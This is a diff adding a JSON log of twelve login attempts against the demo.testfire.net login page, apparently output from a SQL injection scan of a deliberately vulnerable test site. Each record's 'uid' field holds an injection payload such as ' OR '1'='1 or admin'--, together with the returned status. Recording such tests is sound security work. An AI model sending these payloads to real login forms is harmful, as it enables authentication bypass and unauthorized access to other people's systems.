@@ -1,0 +1,74 @@
+[
+ {
+  "uid": "'",
+  "passw": "x",
+  "status": 200,
+  "url": "http://demo.testfire.net/login.jsp"
+ },
+ {
+  "uid": "'",
+  "passw": "",
+  "status": 200,
+  "url": "http://demo.testfire.net/login.jsp"
+ },
+ {
+  "uid": "\"",
+  "passw": "x",
+  "status": 200,
+  "url": "http://demo.testfire.net/login.jsp"
+ },
+ {
+  "uid": "\"",
+  "passw": "",
+  "status": 200,
+  "url": "http://demo.testfire.net/login.jsp"
+ },
+ {
+  "uid": "' OR '1'='1",
+  "passw": "",
+  "status": 200,
+  "url": "http://demo.testfire.net/login.jsp"
+ },
+ {
+  "uid": "' OR 1=1--",
+  "passw": "",
+  "status": 200,
+  "url": "http://demo.testfire.net/login.jsp"
+ },
+ {
+  "uid": "1; SELECT 1",
+  "passw": "x",
+  "status": 200,
+  "url": "http://demo.testfire.net/login.jsp"
+ },
+ {
+  "uid": "1; SELECT 1",
+  "passw": "",
+  "status": 200,
+  "url": "http://demo.testfire.net/login.jsp"
+ },
+ {
+  "uid": "admin'--",
+  "passw": "x",
+  "status": 200,
+  "url": "http://demo.testfire.net/login.jsp"
+ },
+ {
+  "uid": "admin'--",
+  "passw": "",
+  "status": 200,
+  "url": "http://demo.testfire.net/login.jsp"
+ },
+ {
+  "uid": "' OR '1'='1'--",
+  "passw": "",
+  "status": 200,
+  "url": "http://demo.testfire.net/login.jsp"
+ },
+ {
+  "uid": "1' OR '1'='1",
+  "passw": "",
+  "status": 200,
+  "url": "http://demo.testfire.net/login.jsp"
+ }
+]
